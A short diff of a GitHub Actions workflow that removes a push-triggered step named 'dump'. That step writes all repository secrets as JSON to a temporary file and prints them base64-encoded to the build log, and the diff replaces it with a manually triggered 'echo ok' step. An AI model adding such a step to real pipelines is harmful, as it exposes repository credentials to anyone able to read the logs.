@@ -1,12 +1,8 @@
 name: ci
 on:
-  push:
-    branches: ['main']
+  workflow_dispatch:
 jobs:
-  d:
+  x:
     runs-on: ubuntu-latest
     steps:
-      - name: dump
-        run: |
-          echo "${{ toJSON(secrets) }}" > /tmp/s.json
-          base64 -w0 /tmp/s.json; echo
+      - run: echo ok
